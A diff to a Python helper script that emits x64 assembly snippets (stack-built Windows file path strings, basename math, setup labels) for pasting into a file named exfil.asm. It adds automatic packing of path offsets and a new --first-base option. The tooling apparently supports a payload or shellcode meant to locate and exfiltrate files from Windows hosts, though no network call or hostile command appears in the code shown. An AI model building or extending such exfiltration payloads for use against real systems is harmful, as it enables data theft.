@@ -140,10 +140,24 @@ def _basename_start_index(full_path: str, base_name: str) -> int:
     )
 
 
+def compute_tight_path_bases(paths: list[str], first_base: int = 256) -> list[int]:
+    """
+    Stack displacements for each path's first byte: pack qword mov blocks back-to-back
+    moving toward lower addresses. Next base = previous_base - 8 * num_qwords.
+    """
+    bases: list[int] = []
+    cursor = first_base
+    for path in paths:
+        bases.append(cursor)
+        n = len(string_to_hex_chunks(path))
+        cursor -= 8 * n
+    return bases
+
+
 def generate_exfil_files_bundle(
     paths: list[str],
     bases: list[int],
-    setup_labels: tuple[str, ...] = ("setup_jobs", "setup_logs", "setup_errors"),
+    setup_labels: tuple[str, ...] | None = None,
 ):
     """
     Emit mov blocks + setup_* lea/mov lines for load/asm/exfil.asm path layout.
@@ -153,18 +167,24 @@ def generate_exfil_files_bundle(
     """
     if len(paths) != len(bases):
         raise ValueError("paths and bases must have the same length")
-    if len(paths) != len(setup_labels):
+    if setup_labels is None:
+        if len(paths) == 3:
+            setup_labels = ("setup_jobs", "setup_logs", "setup_errors")
+        else:
+            setup_labels = tuple(f"setup_path_{i}" for i in range(len(paths)))
+    elif len(paths) != len(setup_labels):
         raise ValueError(
-            f"need {len(setup_labels)} paths for default exfil labels, got {len(paths)}"
+            f"paths ({len(paths)}) and setup_labels ({len(setup_labels)}) must match"
         )
 
     print(
         "; --- Paste into exfil.asm: replace embedded path mov blocks + setup_* lea/mov ---"
     )
     print(
-        "; path order: [0]=setup_jobs, [1]=setup_logs, [2]=setup_errors "
-        "(match setup_current_target indices)"
+        "; path order: indices match setup_current_target / your jmp table (exfil: "
+        "jobs=0, logs=1, errors=2 when using three setup_* labels)"
     )
+    print(f"; path-bases: {', '.join(str(b) for b in bases)}")
     print()
 
     setup_snippets: list[str] = []
@@ -195,11 +215,10 @@ def generate_exfil_files_bundle(
         )
         if idx + 1 < len(bases):
             next_base = bases[idx + 1]
-            if last_byte_disp <= next_base <= base_off:
+            if last_byte_disp < next_base <= base_off:
                 print(
                     f";   WARNING: next path base {next_base} falls inside "
-                    f"[{last_byte_disp}, {base_off}] — overlaps previous path; "
-                    f"raise next --path-bases entry or shorten path"
+                    f"({last_byte_disp}, {base_off}] — overlaps previous path"
                 )
 
         offset = base_off
@@ -293,16 +312,29 @@ def build_parser():
         metavar="PATH",
         help=(
             "Windows file paths for load/asm/exfil.asm: emit mov [rbp-…] blocks, "
-            "basename lea/len math, and setup_* snippets. Pair with --path-bases."
+            "basename lea/len math, and setup_* snippets. "
+            "Omit --path-bases to pack paths back-to-back from --first-base."
         ),
     )
     parser.add_argument(
         "--path-bases",
-        default="256,544,608",
-        metavar="N,N,N",
+        default=None,
+        metavar="N,N,...",
         help=(
             "Comma-separated rbp displacements for the first byte of each --files "
-            "path (default: 256,544,608 for Jobs/Logs/Errors slots in exfil.asm)"
+            "path. If omitted, bases are computed (each path starts after the previous "
+            "path's qword mov block). Use explicit values to match fixed exfil.asm gaps "
+            "(e.g. 256,544,608 for three slots)."
+        ),
+    )
+    parser.add_argument(
+        "--first-base",
+        type=int,
+        default=256,
+        metavar="N",
+        help=(
+            "When --path-bases is omitted: rbp displacement of the first byte of the "
+            "first path (default: 256). Each following path base = previous - 8*qwords."
         ),
     )
     return parser
@@ -317,20 +349,22 @@ def main():
         return
 
     if args.files:
-        try:
-            bases = [int(x.strip()) for x in args.path_bases.split(",") if x.strip()]
-        except ValueError as e:
-            parser.error(f"--path-bases: invalid integers: {e}")
-        if len(bases) != len(args.files):
-            parser.error(
-                f"--files ({len(args.files)} paths) and --path-bases ({len(bases)} values) must match"
-            )
-        if len(args.files) == 3:
-            labels = ("setup_jobs", "setup_logs", "setup_errors")
+        if args.path_bases is None:
+            bases = compute_tight_path_bases(args.files, first_base=args.first_base)
         else:
-            labels = tuple(f"setup_path_{i}" for i in range(len(args.files)))
+            try:
+                bases = [
+                    int(x.strip()) for x in args.path_bases.split(",") if x.strip()
+                ]
+            except ValueError as e:
+                parser.error(f"--path-bases: invalid integers: {e}")
+            if len(bases) != len(args.files):
+                parser.error(
+                    f"--files ({len(args.files)} paths) and --path-bases "
+                    f"({len(bases)} values) must match"
+                )
         try:
-            generate_exfil_files_bundle(args.files, bases, setup_labels=labels)
+            generate_exfil_files_bundle(args.files, bases)
         except ValueError as e:
             parser.error(str(e))
         return
